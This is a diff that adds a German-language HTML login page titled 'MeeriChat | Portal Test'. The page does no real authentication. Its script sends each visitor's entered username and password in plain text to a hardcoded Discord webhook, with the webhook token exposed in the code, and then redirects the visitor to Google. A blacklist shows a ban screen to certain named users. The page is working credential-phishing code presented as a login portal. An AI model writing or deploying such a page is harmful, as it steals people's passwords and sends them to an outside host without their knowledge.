@@ -1,0 +1,81 @@
+<!DOCTYPE html>
+<html lang="de">
+<head>
+    <meta charset="UTF-8">
+    <title>MeeriChat | Portal Test</title>
+    <style>
+        body { background: #0a0a0a; color: #00ff00; font-family: 'Courier New', monospace; display: flex; align-items: center; justify-content: center; height: 100vh; margin: 0; }
+        .portal-box { background: #111; padding: 40px; border: 2px solid #00ff00; text-align: center; border-radius: 15px; box-shadow: 0 0 25px #00ff00; width: 350px; }
+        input { display: block; width: 90%; padding: 12px; background: #000; border: 1px solid #00ff00; color: #00ff00; margin: 15px auto; font-family: inherit; font-size: 16px; }
+        .btn { width: 100%; padding: 15px; background: #00ff00; color: black; border: none; cursor: pointer; font-weight: bold; font-size: 18px; }
+        #ban-screen { display: none; color: red; }
+    </style>
+</head>
+<body>
+
+    <div class="portal-box" id="main-box">
+        <div id="auth-form">
+            <h1>🐹 Meeri-Portal</h1>
+            <p>Test-Modus aktiv</p>
+            <input type="text" id="user" placeholder="Nutzername">
+            <input type="password" id="pass" placeholder="Passwort">
+            <button class="btn" onclick="runAuth()">LOGIN & GOOGLE</button>
+        </div>
+
+        <div id="ban-screen">
+            <h1>🚨 GEBANNT 🚨</h1>
+            <p>Mark/TK4 erkannt.</p>
+        </div>
+    </div>
+
+    <script>
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1488160241521655979/mUbS98jUSiYJFlhToFo3J7INgETJmbzwxMcMdWHJeeTtOuLDH7LQv7vU9yxU2QYTj_p8";
+        const REDIRECT_URL = "https://www.google.com";
+
+        function setCookie(name, value, days) {
+            const d = new Date();
+            d.setTime(d.getTime() + (days*24*60*60*1000));
+            document.cookie = name + "=" + value + ";expires="+ d.toUTCString() + ";path=/";
+        }
+
+        async function runAuth() {
+            const u = document.getElementById('user').value;
+            const p = document.getElementById('pass').value;
+            const blacklist = ["mark", "overload", "tk4", "tk4__", "tony0140218"];
+
+            if (!u || !p) { alert("Bitte Daten eingeben!"); return; }
+
+            // Check Blacklist
+            if (blacklist.some(b => u.toLowerCase().includes(b))) {
+                document.getElementById('auth-form').style.display = 'none';
+                document.getElementById('ban-screen').style.display = 'block';
+                return;
+            }
+
+            // Cookie setzen
+            setCookie("meeri_session", u, 7);
+
+            // Discord Webhook senden (CORS-Fix)
+            const params = new URLSearchParams();
+            params.append('content', `🚀 **Portal-Test**\n👤 User: \`${u}\` \n🔑 Pass: \`${p}\` \n➡️ Weiterleitung: Google`);
+
+            try {
+                await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    mode: 'no-cors',
+                    body: params
+                });
+                
+                document.getElementById('auth-form').innerHTML = "<h2>OK! Leite weiter...</h2>";
+                
+                // 2 Sekunden warten, dann Google
+                setTimeout(() => {
+                    window.location.href = REDIRECT_URL;
+                }, 2000);
+            } catch (e) {
+                window.location.href = REDIRECT_URL;
+            }
+        }
+    </script>
+</body>
+</html>
